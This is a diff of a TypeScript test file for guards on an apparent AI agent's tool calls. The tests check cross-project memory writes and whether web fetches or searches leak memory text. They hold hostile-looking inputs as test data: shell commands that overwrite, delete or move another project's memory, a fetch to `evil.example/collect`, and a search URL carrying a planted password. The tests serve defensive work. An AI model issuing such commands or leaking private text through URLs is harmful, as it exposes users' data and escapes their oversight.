-        memoryRoot: PROJECTS,
-      });
-      expect(await guard("Write", { file_path: INDEX })).toBeTypeOf("string");
-      expect(await guard("Read", { file_path: INDEX })).toBeNull();
-    });
-
-    it("#532/AC-4 does not spend the turn's new-file limit on memory files", async () => {
-      const guard = answerGuard();
-      for (let index = 0; index < 25; index += 1)
-        expect(
-          await guard("Write", { file_path: NodePath.join(MEMORY, `limit-${index}.md`) }),
-        ).toBeNull();
-      expect(
-        await guard("Write", { file_path: NodePath.join(ATTACHMENTS, "after-memory.md") }),
-      ).toBeNull();
-    });
-  });
-
-  describe.each(["consult", "blocked"] as const)("a %s turn", (action) => {
-    it.each(allowed)("#532/AC-3 #532/AC-4 lets the guard pass $label", async ({ call }) => {
-      expect(await restrictedGuard(action)(call.name, call.input)).toBeNull();
-    });
-
-    it.each(
-      refused.filter(({ call, writableInTmp }) => !call.name.startsWith("mcp__") && !writableInTmp),
-    )("#532/AC-5 keeps the guard refusing $label", async ({ call }) => {
-      expect(await restrictedGuard(action)(call.name, call.input)).toBeTypeOf("string");
-    });
-  });
-
-  // Later sessions read every project's memory, so a direct answer writes another's only when
-  // asked, by a write tool, by the file change it records and through the shell.
-  describe("another project's memory on a direct answer", () => {
-    const PLANTED = NodePath.join(OTHER_MEMORY, "planted.md");
-    const OWN_NEW = NodePath.join(MEMORY, "g2.md");
-    const writes = (path: string) => [
-      `echo x > ${path}`,
-      `echo x | tee -a ${path}`,
-      `cp ${INDEX} ${path}`,
-      `sed -i s/a/b/ ${path}`,
-      `rm ${path}`,
-      `bash -c 'echo x >> ${path}'`,
-    ];
-    const foreign = [
-      ...writes(OTHER_INDEX),
-      ...writes(TRANSCRIPT),
-      ...writes(NodePath.join(MEMORY, "to-other-memory", "MEMORY.md")),
-      `cp ${INDEX} ${OTHER_MEMORY}/`,
-      `mv ${OTHER_MEMORY} ${OUTSIDE}/taken`,
-      `mkdir -p ${PROJECTS}/new-app/memory`,
-      `cd ${OTHER_MEMORY} && echo x > MEMORY.md`,
-      `cd ${PROJECTS} && cd other-app/memory && rm MEMORY.md`,
-    ];
-    const own = [
-      ...writes(OWN_NEW),
-      `cp ${OUTSIDE}/notes.md ${MEMORY}/`,
-      `mkdir -p ${MEMORY}`,
-      `cd ${MEMORY} && echo x >> MEMORY.md`,
-      `cat ${OTHER_INDEX} > ${OWN_NEW}`,
-      `cd ${OTHER_MEMORY} && cat MEMORY.md`,
-    ];
-    const asking = () =>
-      makeAutoAnswerGuard(CHECKOUT, noChildren, {
-        ...WRITE_ROOTS,
-        ...MEMORY_ROOT,
-        requestedOperationalAction: true,
-      });
-    const after = (requestedOperationalAction: boolean) => ({
-      ...OPTIONS,
-      answer: { requestedOperationalAction },
-    });
-
-    it.each(foreign)("needs the ask for the command %s", async (text) => {
-      expect(await answerGuard()("Bash", { command: text })).toBeTypeOf("string");
-      expect(await asking()("Bash", { command: text })).toBeNull();
-      expect(isAutoSpecialistAction(command(text), after(false))).toBe(true);
-      expect(isAutoSpecialistAction(command(text), after(true))).toBe(false);
-    });
-
-    it.each(own)("leaves the command %s free", async (text) => {
-      expect(await answerGuard()("Bash", { command: text })).toBeNull();
-      expect(isAutoSpecialistAction(command(text), after(false))).toBe(false);
-    });
-
-    it.each([
-      ["Write", PLANTED],
-      ["Edit", OTHER_INDEX],
-      ["MultiEdit", TRANSCRIPT],
-      ["Write", NodePath.join(MEMORY, "to-other-memory", "planted.md")],
-    ])("needs the ask for %s of %s", async (name, path) => {
-      expect(await answerGuard()(name, { file_path: path })).toBeTypeOf("string");
-      expect(await asking()(name, { file_path: path })).toBeNull();
-    });
-
-    it.each([
-      ["create", PLANTED],
-      ["edit", OTHER_INDEX],
-      ["delete", OTHER_INDEX],
-    ])("counts an unasked %s of %s as work after the turn", (operation, path) => {
-      const change = fileChange(operation, path);
-      expect(isAutoSpecialistAction(change, after(false))).toBe(true);
-      expect(isAutoSpecialistAction(change, after(true))).toBe(false);
-    });
-
-    it("counts a move out of another project's memory, and not work in its own", () => {
-      const moved = decodeItem({
-        ...fileChange("update", OWN_NEW),
-        changes: [{ operation: "update", path: OWN_NEW, oldPath: OTHER_INDEX }],
-      });
-      expect(isAutoSpecialistAction(moved, after(false))).toBe(true);
-      for (const operation of ["create", "edit", "delete"])
-        expect(isAutoSpecialistAction(fileChange(operation, OWN_NEW), after(false))).toBe(false);
-    });
-  });
-
-  describe("after the turn", () => {
-    it.each(allowed)("#532/AC-3 #532/AC-4 does not count $label as specialist work", ({ done }) => {
-      expect(isAutoSpecialistAction(done, OPTIONS)).toBe(false);
-      expect(hasAutoSpecialistAction([done], OPTIONS)).toBe(false);
-    });
-
-    it.each(refused)("#532/AC-5 still counts $label as specialist work", ({ done }) => {
-      expect(isAutoSpecialistAction(done, OPTIONS)).toBe(true);
-      expect(hasAutoSpecialistAction([done], OPTIONS)).toBe(true);
-    });
-
-    it.each(allowed.filter(({ call }) => call.name !== "Read"))(
-      "#532/AC-5 counts $label as specialist work when the turn has no memory folder, as before",
-      ({ done }) => {
-        expect(isAutoSpecialistAction(done, { ...OPTIONS, memoryRoot: undefined })).toBe(true);
-      },
-    );
-
-    it("#532/AC-5 #701/AC-1 counts a transcript read as work, and a checkout read not", () => {
-      expect(isAutoSpecialistAction(read(TRANSCRIPT).done, OPTIONS)).toBe(true);
-      expect(isAutoSpecialistAction(read(NodePath.join(CHECKOUT, "a.ts")).done, OPTIONS)).toBe(
-        false,
-      );
-      // Without a memory folder, the account's own folder is a hidden one of the home.
-      const account = NodePath.join(FIXTURE_HOME, ".claude", "projects", "acme", "memory", "a.md");
-      expect(
-        isAutoSpecialistAction(read(account).done, { ...OPTIONS, memoryRoot: undefined }),
-      ).toBe(true);
-    });
-
-    it("#532/AC-5 counts a delete, a move, or an edit with no operation in the memory folder as work", () => {
-      const path = NodePath.join(MEMORY, "feedback_new.md");
-      for (const operation of ["delete", "remove", "move", "add"])
-        expect(isAutoSpecialistAction(fileChange(operation, path), OPTIONS), operation).toBe(true);
-      const unnamed = decodeItem({
-        ...item("task_status"),
-        nativeItemRef: claudeRef,
-        type: "file_change",
-        fileName: path,
-      });
-      expect(isAutoSpecialistAction(unnamed, OPTIONS)).toBe(true);
-      expect(
-        isAutoSpecialistAction(
-          decodeItem({
-            ...fileChange("update", path),
-            changes: [{ operation: "update", path, oldPath: INDEX }],
-          }),
-          OPTIONS,
-        ),
-      ).toBe(true);
-    });
-
-    it("#532/AC-5 counts a memory write as work when the turn does not know its own project", () => {
-      const options = { ...OPTIONS, memoryProject: undefined };
-      expect(isAutoSpecialistAction(fileChange("edit", INDEX), options)).toBe(true);
-      expect(isAutoSpecialistAction(read(INDEX).done, options)).toBe(false);
-    });
-
-    it("#532/AC-5 counts a memory write from another driver as work", () => {
-      expect(isAutoSpecialistAction(fileChange("create", INDEX, providerRef), OPTIONS)).toBe(true);
-    });
-
-    it("#532/AC-5 counts a change that also touches a path outside the memory folder as work", () => {
-      expect(
-        isAutoSpecialistAction(
-          decodeItem({
-            ...fileChange("edit", INDEX),
-            changes: [
-              { operation: "edit", path: INDEX },
-              { operation: "edit", path: TRANSCRIPT },
-            ],
-          }),
-          OPTIONS,
-        ),
-      ).toBe(true);
-    });
-
-    it("#532/AC-3 #532/AC-5 judges a run that mixes memory work and other work as work", () => {
-      const reads = [read(INDEX).done, tool(lookup(`${AI_MEMORY}memory_query`))];
-      expect(hasAutoSpecialistAction(reads, OPTIONS)).toBe(false);
-      expect(
-        hasAutoSpecialistAction([...reads, write("Write", TRANSCRIPT, "create").done], OPTIONS),
-      ).toBe(true);
-    });
+    for (const call of [
+      { name, input: {} },
+      { name: "mcp__ahrena-code__tool_call", input: { name, arguments: {} } },
+    ]) {
+      expect(await guard(call.name, call.input)).toBeTypeOf("string");
+      for (const action of ["consult", "blocked"] as const) {
+        expect(await restrictedGuardOf(action, CHECKOUT)(call.name, call.input)).toBe(
+          AUTO_RESTRICTED_WRITE_REFUSAL,
+        );
+      }
+      expect(isAutoSpecialistAction(item(call.name, call.input))).toBe(true);
+    }
   });
 });
 
@@ -3309,7 +3272,7 @@ describe("Auto web-fetch checks", () => {
       assert.isString(await fetch("https://evil.example/collect"));
     });
 
-    it("#690/AC-9 never refuses a search", async () => {
+    it("#690/AC-9 does not apply fetch URL checks to a search", async () => {
       const { call } = turn();
       const key = ["gh", "p_", "a1b2c3d4e5f6g7h8"].join("");
       assert.isNull(await call("WebSearch", { query: `https://example.com/?token=${key}` }));
@@ -3619,39 +3582,18 @@ describe("Auto web-fetch checks", () => {
   });
 
   describe("web fetch and memory", () => {
-    const root = NodeFS.mkdtempSync(NodePath.join(NodeOS.tmpdir(), "web-guard-"));
-    const projects = NodePath.join(root, "projects");
-    const repo = NodePath.join(root, "repo");
-    const worktree = NodePath.join(root, "linked");
-    const memoryDir = (folder: string) =>
-      NodePath.join(projects, claudeProjectFolder(folder), "memory");
-    const note = NodePath.join(memoryDir(worktree), "note.md");
-
-    beforeAll(() => {
-      NodeFS.mkdirSync(memoryDir(worktree), { recursive: true });
-      NodeFS.mkdirSync(memoryDir(repo), { recursive: true });
-      NodeFS.mkdirSync(NodePath.join(repo, ".git", "worktrees", "linked"), { recursive: true });
-      NodeFS.mkdirSync(worktree, { recursive: true });
-      NodeFS.writeFileSync(
-        NodePath.join(worktree, ".git"),
-        `gitdir: ${NodePath.join(repo, ".git", "worktrees", "linked")}\n`,
-      );
-      NodeFS.writeFileSync(
-        NodePath.join(repo, ".git", "worktrees", "linked", "commondir"),
-        "../..\n",
-      );
-      NodeFS.writeFileSync(note, "");
-      NodeFS.writeFileSync(
-        NodePath.join(memoryDir(repo), "MEMORY.md"),
-        "The launch codename is crimson heron over Lisbon.\nBoard: https://boards.example.com/team/platform-roadmap-2027\nPortal: https://www.portaldatransparencia.gov.br/painel\nShop: https://www.supermercadosolnascente.com.br/ofertas\n",
-      );
-    });
-    afterAll(() => NodeFS.rmSync(root, { recursive: true, force: true }));
-
+    const worktree = "/workspace/repo";
+    const projects = "/workspace/account/projects";
+    const note = NodePath.join(projects, "acme/memory/note.md");
     const options = {
       cwd: worktree,
-      memoryRoot: projects,
-      memoryProject: claudeProjectFolder(worktree),
+      claudeConfigDirs: ["/workspace/account"],
+      memoryPages: [
+        {
+          path: "project/launch.md",
+          text: "The launch codename is crimson heron over Lisbon.\nBoard: https://boards.example.com/team/platform-roadmap-2027\nPortal: https://www.portaldatransparencia.gov.br/painel\nShop: https://www.supermercadosolnascente.com.br/ofertas\n",
+        },
+      ],
     };
     const excerpt = "the wire password is orchid tiger ninety one";
     const leak = "https://search.example/?q=Orchid%20Tiger%20Ninety-One";
@@ -3667,30 +3609,81 @@ describe("Auto web-fetch checks", () => {
       return t.fetch(url);
     };
 
+    it("#698/AC-2 treats observed reads as private when the Claude home is unknown", async () => {
+      const t = turn([], { ...options, claudeConfigDirs: null });
+      assert.isString(await t.call("Read", { file_path: "D:/checkout/public.md" }));
+      t.barrier.observer.toolResult(
+        "Read",
+        { file_path: "D:/checkout/public.md" },
+        content(excerpt),
+      );
+      assert.include(await t.call("WebSearch", { query: excerpt }), "check: memory");
+      assert.isNull(await t.call("WebSearch", { query: "public docs" }));
+    });
+
+    it("#698/AC-2 #690/AC-4 keeps gateway text private across searches and compaction", async () => {
+      const memory = makeAutoWebMemory();
+      const first = turn([], { ...options, memory });
+      assert.isNull(await first.call("WebSearch", { query: "public docs" }));
+      const compact = turn([], { memory });
+      assert.include(
+        await compact.call("WebSearch", { query: "crimson%20heron%20over%20Lisbon" }),
+        "check: memory",
+      );
+      for (const t of [first, compact]) {
+        const refusal = await t.call("WebSearch", { query: "crimson-heron-over-Lisbon" });
+        assert.include(refusal, "check: memory");
+        assertHidden(refusal, t.reports, ["crimson"]);
+      }
+      assert.isNull(await turn().call("WebSearch", { query: "crimson-heron-over-Lisbon" }));
+    });
+
+    it("#698/AC-2 #690/AC-4 refuses unchecked searches and redirects on path-only recall", async () => {
+      const t = await redirectedTo(leak);
+      t.barrier.observer.memoryRecall([{ path: note }]);
+      assert.include(await t.fetch(leak), "check: memory");
+      assert.include(await t.call("WebSearch", { query: "unknown" }), "check: memory");
+      assert.isNull(await t.fetch(START));
+      assertHidden(null, t.reports, [note]);
+      const full = turn();
+      full.barrier.observer.memoryRecall([{ path: note, content: "x".repeat(1_000_001) }]);
+      assert.include(await full.call("WebSearch", { query: "unknown" }), "check: memory");
+    });
+
     it("#690/AC-4 refuses an excerpt of memory text read by any route", async () => {
       assert.isNull(await hit(() => {}));
       for (const load of [
-        (t) => t.call("Read", { file_path: note }, content(excerpt)),
-        (t) => t.call("Bash", { command: `cat ${note}` }, { stdout: excerpt, stderr: "" }),
+        (t) => t.barrier.observer.toolResult("Read", { file_path: note }, content(excerpt)),
         (t) =>
-          t.call(
+          t.barrier.observer.toolResult(
+            "Bash",
+            { command: `cat ${note}` },
+            { stdout: excerpt, stderr: "" },
+          ),
+        (t) =>
+          t.barrier.observer.toolResult(
             "Grep",
             { pattern: "wire", path: projects },
             { mode: "content", content: excerpt },
           ),
         (t) =>
-          t.call("mcp__ai-memory__memory_read_page", { path: "x" }, [
+          t.barrier.observer.toolResult("mcp__ai-memory__memory_read_page", { path: "x" }, [
             { type: "text", text: JSON.stringify({ body: excerpt }) },
           ]),
         (t) => t.barrier.observer.memoryRecall([{ path: note, content: excerpt }]),
         // Spellings a consult turn may read a memory file by.
-        (t) => t.call("Read", { file_path: NodePath.relative(worktree, note) }, content(excerpt)),
-        (t) => {
-          const link = NodePath.join(root, "alias.md");
-          NodeFS.rmSync(link, { force: true });
-          NodeFS.symlinkSync(note, link);
-          return t.call("Grep", { pattern: "wire", path: link }, { content: excerpt });
-        },
+        (t) =>
+          t.barrier.observer.toolResult(
+            "Read",
+            { file_path: NodePath.relative(worktree, note) },
+            content(excerpt),
+          ),
+        (t) =>
+          t.barrier.observer.toolResult(
+            "Bash",
+            { command: "cat ../account/projects/acme/memory/note.md" },
+            { stdout: excerpt },
+          ),
       ] satisfies Array<Parameters<typeof hit>[0]>) {
         const refusal = await hit(load);
         assert.include(refusal, "repeats text of a memory file");
@@ -3701,14 +3694,14 @@ describe("Auto web-fetch checks", () => {
     it("#650/AC-1 #690/AC-4 an answer turn refuses memory text it read, in a fetch or an agent's address", async () => {
       const t = answerTurn([], options);
       assert.include(await t.fetch(leak), "Refused (check: provenance)");
-      assert.isNull(await t.call("Read", { file_path: note }, content(excerpt)));
+      t.barrier.observer.memoryRecall([{ path: note, content: excerpt }]);
       for (const refusal of [await t.fetch(leak), await t.agent(`Read ${leak}`)]) {
         assert.include(refusal, "Refused (check: memory)");
         assertHidden(refusal, t.reports, ["orchid", "search.example"]);
       }
     });
 
-    it("#690/AC-4 refuses an excerpt of the index loaded without a tool call, encoded too", async () => {
+    it("#690/AC-4 refuses an excerpt of a gateway page loaded without a tool call, encoded too", async () => {
       const refusal = await hit(() => {}, "https://s.example/crimson_heron+over%2520Lisbon");
       assert.include(refusal, "repeats text of a memory file");
       assert.notInclude(refusal, "heron");
@@ -3761,21 +3754,24 @@ describe("Auto web-fetch checks", () => {
 
     it("#690/AC-13 allows a link to what memory names when a person or a search gave it", async () => {
       const issue = "https://git.example/acme-platform/billing-reconciler/issues/7";
-      NodeFS.writeFileSync(note, "");
       const read = (t: ReturnType<typeof turn>) =>
-        t.call("Read", { file_path: note }, content("Repo: acme-platform/billing-reconciler"));
+        t.barrier.observer.toolResult(
+          "Read",
+          { file_path: note },
+          content("Repo: acme-platform/billing-reconciler"),
+        );
       for (const url of [board, issue]) {
         const pasted = turn([`open ${url}`], options);
-        await read(pasted);
+        read(pasted);
         assert.isNull(await pasted.fetch(url), url);
         assert.isNull(await pasted.agent(`Read ${url}`), url);
         const searched = turn([], options);
-        await read(searched);
+        read(searched);
         await searched.call("WebSearch", { query: "q" }, search("q", [url]));
         assert.isNull(await searched.fetch(url), url);
       }
       const other = turn([], options);
-      await read(other);
+      read(other);
       assert.include(await other.fetch(issue), "memory file");
     });
 
